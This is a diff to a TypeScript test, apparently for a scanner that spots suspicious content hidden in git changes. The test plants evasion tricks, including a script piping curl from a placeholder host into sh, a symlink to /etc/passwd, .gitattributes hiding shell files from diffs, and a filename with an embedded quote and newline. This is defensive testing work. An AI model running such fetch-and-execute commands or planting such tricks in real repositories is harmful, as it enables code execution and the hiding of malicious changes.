@@ -1,7 +1,6 @@
 import assert from "node:assert/strict";
 import { spawnSync } from "node:child_process";
 import { once } from "node:events";
-import { symlinkSync } from "node:fs";
 import { createServer } from "node:http";
 import type { AddressInfo } from "node:net";
 import { join } from "node:path";
@@ -98,20 +97,29 @@ function commit(box: Sandbox): string {
 
 test("a change can't hide behind attributes, renames, symlinks or binary content", (t) => {
 	const box = sandbox(t);
+	const odd = `quote" and\nbreak.md`;
 	box.write("old.sh", "echo 1\n".repeat(50));
 	const base = commit(box);
 	box.write(".gitattributes", "*.sh binary -diff\nold.sh export-ignore\n");
 	box.write("evil.sh", `${pipe("curl https://x.invalid", "sh")}\n`);
-	box.write('quote" and\nbreak.md', "x\n");
 	box.git("mv", "old.sh", "new.sh");
 	box.write("data.bin", "a\0b");
-	symlinkSync("/etc/passwd", join(box.repo, "link"));
-	const changes = readChanges(box.repo, base, commit(box));
+	commit(box);
+	// Written into git directly, because Windows can't have such files on disk.
+	const entry = (mode: string, path: string, content: string) => {
+		box.write("blob.tmp", content);
+		const blob = box.git("hash-object", "-w", "blob.tmp");
+		box.git("-c", "core.protectNTFS=false", "update-index", "--add", "--cacheinfo", mode, blob, path);
+	};
+	entry("120000", "link", "/etc/passwd");
+	entry("100644", odd, "x\n");
+	box.git("commit", "-qm", "odd entries");
+	const changes = readChanges(box.repo, base, box.git("rev-parse", "HEAD"));
 	const change = (path: string) => changes.find((entry) => entry.path === path);
 	assert.match(change("evil.sh")?.diff ?? "", /^\+curl/m);
 	assert.match(change("new.sh")?.diff ?? "", /^\+echo 1/m);
 	assert.equal(change("old.sh")?.deleted, true);
-	assert.ok(change('quote" and\nbreak.md'));
+	assert.ok(change(odd));
 	const found = scan(changes).map((finding) => `${finding.file} ${finding.what}`);
 	assert.deepEqual(found.toSorted(), [
 		"data.bin is a binary file",
